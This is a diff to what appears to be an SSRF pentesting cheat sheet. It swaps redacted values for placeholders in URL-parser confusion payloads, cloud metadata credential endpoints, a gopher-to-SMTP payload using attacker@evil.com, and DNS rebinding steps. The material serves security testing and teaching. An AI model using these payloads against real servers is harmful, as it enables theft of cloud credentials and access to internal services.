@@ -10,7 +10,7 @@ Different URL parsers interpret ambiguous URLs differently. This is the core of 
 
 ### 1.1 Authority Parsing (Who Is the Host?)
 
-Test URL: `http://<EMAIL-REDACTED>/path`
+Test URL: `http://evil.com@safe.com/path`
 
 | Parser | Resolved Host | Notes |
 |---|---|---|
@@ -58,7 +58,7 @@ Test URL: `http://evil.com#@safe.com/path`
 
 ### 1.4 Null Byte / Encoded Separator
 
-Test URL: `http://<EMAIL-REDACTED>/` and `http://<EMAIL-REDACTED>/`
+Test URL: `http://safe.com%00@evil.com/` and `http://safe.com%23@evil.com/`
 
 | Parser | Behavior |
 |---|---|
@@ -86,7 +86,7 @@ Test URL: `http://[::ffff:127.0.0.1]` and `http://[::ffff:169.254.169.254]`
 
 ### 1.6 Port Handling Differences
 
-Test URL: `http://safe.com:<EMAIL-REDACTED>/`
+Test URL: `http://safe.com:80@evil.com/`
 
 | Parser | Resolved Host |
 |---|---|
@@ -134,7 +134,7 @@ PUT http://169.254.169.254/latest/api/token
 X-aws-ec2-metadata-token-ttl-seconds: 21600
 # Step 2:
 GET http://169.254.169.254/latest/meta-data/
-X-aws-ec2-metadata-token: <REDACTED>
+X-aws-ec2-metadata-token: TOKEN_FROM_STEP1
 
 # ECS Task Metadata (containers)
 http://169.254.170.2/v2/credentials/<GUID>
@@ -206,16 +206,16 @@ http://169.254.169.254/metadata/v1/floating_ip/ipv4/active
 
 ```
 # No auth header required
-http://100.100.100.200/latest/meta-data/
-http://100.100.100.200/latest/meta-data/instance-id
-http://100.100.100.200/latest/meta-data/hostname
-http://100.100.100.200/latest/meta-data/image-id
-http://100.100.100.200/latest/meta-data/region-id
-http://100.100.100.200/latest/meta-data/ram/security-credentials/
-http://100.100.100.200/latest/meta-data/ram/security-credentials/ROLE_NAME
-http://100.100.100.200/latest/user-data
-http://100.100.100.200/latest/meta-data/private-ipv4
-http://100.100.100.200/latest/meta-data/eipv4
+http://198.51.100.200/latest/meta-data/
+http://198.51.100.200/latest/meta-data/instance-id
+http://198.51.100.200/latest/meta-data/hostname
+http://198.51.100.200/latest/meta-data/image-id
+http://198.51.100.200/latest/meta-data/region-id
+http://198.51.100.200/latest/meta-data/ram/security-credentials/
+http://198.51.100.200/latest/meta-data/ram/security-credentials/ROLE_NAME
+http://198.51.100.200/latest/user-data
+http://198.51.100.200/latest/meta-data/private-ipv4
+http://198.51.100.200/latest/meta-data/eipv4
 ```
 
 ### 2.6 Oracle Cloud Infrastructure (OCI)
@@ -336,8 +336,8 @@ gopher://127.0.0.1:25/_HELO%20attacker%0D%0AMAIL%20FROM%3A%3Cattacker%40evil.com
 Decoded:
 ```
 HELO attacker
-MAIL FROM:<<EMAIL-REDACTED>>
-RCPT TO:<<EMAIL-REDACTED>>
+MAIL FROM:<attacker@evil.com>
+RCPT TO:<admin@target.com>
 DATA
 Subject: SSRF Test
 
@@ -400,7 +400,7 @@ DNS rebinding exploits the **time gap between steps 2 and 3**.
 ```
 1. Attacker controls DNS for evil.com
 2. Victim app receives URL: http://evil.com/
-3. App resolves evil.com → 1.2.3.4 (public IP, passes filter)
+3. App resolves evil.com → 192.0.2.4 (public IP, passes filter)
 4. App makes HTTP request to evil.com
 5. DNS TTL has expired; new resolution: evil.com → 127.0.0.1
 6. HTTP library resolves again → gets 127.0.0.1
@@ -411,7 +411,7 @@ DNS rebinding exploits the **time gap between steps 2 and 3**.
 
 ```
 # Authoritative DNS server configuration:
-# Response 1 (filter check): A 1.2.3.4, TTL=0
+# Response 1 (filter check): A 192.0.2.4, TTL=0
 # Response 2 (actual request): A 127.0.0.1, TTL=0
 
 # TTL=0 forces re-resolution on every request
@@ -425,7 +425,7 @@ DNS rebinding exploits the **time gap between steps 2 and 3**.
 # Format: FIRST_IP.SECOND_IP.rbndr.us
 # Example:
 http://7f000001.01020304.rbndr.us/
-# Alternates between 127.0.0.1 and 1.2.3.4
+# Alternates between 127.0.0.1 and 192.0.2.4
 
 # ceye.io — DNS rebinding + OOB exfil
 # singularity — full DNS rebinding attack framework
